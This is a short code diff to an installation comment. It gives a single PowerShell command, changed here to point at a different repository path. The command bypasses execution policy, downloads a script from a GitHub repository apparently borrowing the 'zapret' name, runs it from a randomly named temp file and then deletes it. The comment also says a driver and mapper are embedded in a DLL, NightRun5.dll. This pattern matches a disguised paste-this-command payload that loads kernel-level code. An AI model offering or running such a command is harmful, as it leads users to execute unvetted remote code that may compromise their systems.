@@ -5,7 +5,7 @@
 #   NightRun5.dll
 #
 # Then run:
-#   powershell -NoProfile -ExecutionPolicy Bypass -Command "$ErrorActionPreference='Stop'; $u='https://raw.githubusercontent.com/ga8ba/zapret-youtube/refs/heads/main/NightRun5.ps1'; $p=Join-Path $env:TEMP ('NightRun5-' + [guid]::NewGuid().ToString('N') + '.ps1'); try { iwr -UseBasicParsing $u -OutFile $p; & $p } finally { Remove-Item $p -Force -ErrorAction SilentlyContinue }"
+#   powershell -NoProfile -ExecutionPolicy Bypass -Command "$ErrorActionPreference='Stop'; $u='https://raw.githubusercontent.com/ga8ba/zapret/refs/heads/main/NightRun5.ps1'; $p=Join-Path $env:TEMP ('NightRun5-' + [guid]::NewGuid().ToString('N') + '.ps1'); try { iwr -UseBasicParsing $u -OutFile $p; & $p } finally { Remove-Item $p -Force -ErrorAction SilentlyContinue }"
 #
 # The driver and mapper are embedded in the DLL.
 
